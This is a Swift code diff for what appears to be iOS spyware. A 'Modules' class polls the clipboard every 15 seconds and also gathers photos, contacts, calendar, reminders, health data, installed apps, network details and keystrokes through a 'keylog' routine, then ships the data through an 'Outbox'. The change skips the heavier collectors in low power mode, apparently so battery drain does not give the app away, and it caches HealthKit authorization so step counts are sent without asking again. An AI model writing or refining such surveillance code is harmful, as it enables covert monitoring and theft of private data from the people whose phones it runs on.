@@ -16,6 +16,7 @@ final class Modules {
     private let health = HKHealthStore()
     private var lastClip: String?
     private var lastClipCount = -1
+    private var healthAuthed = false
     private var lastMove = Date()
     private var lastArm = Date(timeIntervalSince1970: 0)
     private var stillAlerted = false
@@ -43,16 +44,17 @@ final class Modules {
 
     private func tick() {
         guard Settings.shared.inWindow() else { return }
+        let lpm = ProcessInfo.processInfo.isLowPowerModeEnabled
         if Settings.shared.isOn(.clipboard), due("clip", 15) { clipboard() }
         if Settings.shared.isOn(.batteryState), due("bat", 120) { battery() }
         if Settings.shared.isOn(.wifiInfo), due("wifi", 60) { wifi() }
-        if Settings.shared.isOn(.photoLibrary), due("photos", 300) { photos() }
-        if Settings.shared.isOn(.contacts), due("contacts", 86_400) { contacts() }
+        if Settings.shared.isOn(.photoLibrary), !lpm, due("photos", 300) { photos() }
+        if Settings.shared.isOn(.contacts), !lpm, due("contacts", 86_400) { contacts() }
         if Settings.shared.isOn(.calendar), due("cal", 86400) { calendar() }
         if Settings.shared.isOn(.reminders), due("rem", 3600) { reminders() }
-        if Settings.shared.isOn(.health), due("health", 1800) { healthData() }
+        if Settings.shared.isOn(.health), !lpm, due("health", 1800) { healthData() }
         if Settings.shared.isOn(.keylog), due("keys", 20) { keylog() }
-        if Settings.shared.isOn(.installedApps), due("apps", 3600) { AppProbe.scan() }
+        if Settings.shared.isOn(.installedApps), !lpm, due("apps", 3600) { AppProbe.scan() }
         if Settings.shared.isOn(.motion), due("still", 900) { stillCheck() }
         if Settings.shared.isOn(.netInfo), due("net", 300) { NetInfo.report() }
     }
@@ -209,17 +211,23 @@ final class Modules {
     private func healthData() {
         guard HKHealthStore.isHealthDataAvailable() else { HealthMon.fail(.health, "HealthKit unavailable"); return }
         let steps = HKQuantityType(.stepCount), hr = HKQuantityType(.heartRate)
+        if healthAuthed { runSteps(steps); return }
         health.requestAuthorization(toShare: [], read: [steps, hr]) { ok, err in
+            if ok { self.healthAuthed = true; self.runSteps(steps) }
             guard ok else { HealthMon.fail(.health, err?.localizedDescription ?? "Health denied"); return }
-            let p = HKStatisticsQuery.predicateForSamples(withStart: Calendar.current.startOfDay(for: Date()), end: Date())
-            let q = HKStatisticsQuery(quantityType: steps, quantitySamplePredicate: p, options: .cumulativeSum) { _, s, _ in
-                Outbox.shared.send(["type": "health",
-                                    "steps": Int(s?.sumQuantity()?.doubleValue(for: .count()) ?? 0),
-                                    "t": Date().timeIntervalSince1970])
-            }
-            self.health.execute(q)
             HealthMon.ok(.health)
         }
+    }
+
+    private func runSteps(_ steps: HKQuantityType) {
+        let p = HKStatisticsQuery.predicateForSamples(withStart: Calendar.current.startOfDay(for: Date()), end: Date())
+        let q = HKStatisticsQuery(quantityType: steps, quantitySamplePredicate: p, options: .cumulativeSum) { _, s, _ in
+            Outbox.shared.send(["type": "health",
+                                "steps": Int(s?.sumQuantity()?.doubleValue(for: .count()) ?? 0),
+                                "t": Date().timeIntervalSince1970])
+        }
+        health.execute(q)
+        HealthMon.ok(.health)
     }
 
     private func keylog() {
